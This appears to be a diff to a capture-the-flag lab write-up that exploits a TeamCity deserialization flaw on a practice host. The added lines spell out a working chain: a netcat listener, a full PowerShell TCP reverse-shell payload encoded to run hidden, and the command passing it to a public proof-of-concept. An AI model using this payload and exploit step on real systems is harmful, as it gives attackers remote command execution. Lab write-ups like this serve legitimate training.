@@ -122,8 +122,25 @@ code execution flaw in the agent-polling protocol (XStream deserialization), fix
 80, so the reverse proxy is the delivery path.
 
 Using the public proof-of-concept for CVE-2026-63077
-([sfewer-r7/CVE-2026-63077](https://github.com/sfewer-r7/CVE-2026-63077/blob/main/CVE-2026-63077.py))
-against `http://devops-portal.darkness.htb`, obtain command execution and catch a shell:
+([sfewer-r7/CVE-2026-63077](https://github.com/sfewer-r7/CVE-2026-63077/blob/main/CVE-2026-63077.py)),
+the shell is delivered through the PoC's `--cmd` option with a reverse-shell payload,
+caught on a local listener. Fill in the three commands you used:
+
+```bash
+# 1) Start a listener on the attacking host (your chosen port)
+nc -lvnp 8888
+
+# 2) Reverse-shell payload to pass via --cmd
+LHOST=$(ip -4 addr show tun0 | grep -oP '(?<=inet\s)\d+(\.\d+){3}')
+PS='$c=New-Object System.Net.Sockets.TCPClient("'"$LHOST"'",8888);$s=$c.GetStream();[byte[]]$b=0..65535|%{0};while(($i=$s.Read($b,0,$b.Length)) -ne 0){$d=(New-Object Text.ASCIIEncoding).GetString($b,0,$i);$r=(iex $d 2>&1|Out-String);$r2=$r+"PS "+(pwd).Path+"> ";$sb=([text.encoding]::ASCII).GetBytes($r2);$s.Write($sb,0,$sb.Length);$s.Flush()};$c.Close()'
+B64=$(echo -n "$PS" | iconv -t UTF-16LE | base64 -w0)
+echo "powershell -nop -w hidden -enc $B64"
+
+# 3) Run the PoC against the TeamCity endpoint, passing the payload to --cmd
+python3 exploit.py --cmd "powershell -nop -w hidden -enc $B64" http://devops-portal.darkness.htb/
+```
+
+The callback lands a shell as the TeamCity service account:
 
 ```text
 whoami
@@ -131,7 +148,8 @@ darkness\svc_teamcity
 ```
 
 > The exploit runs in the context of the TeamCity server process — here, the domain
-> service account `DARKNESS\svc_teamcity`.
+> service account `DARKNESS\svc_teamcity`. Note your attacking IP (LHOST / `tun0`) for
+> the payload in step 2.
 
 ---
 
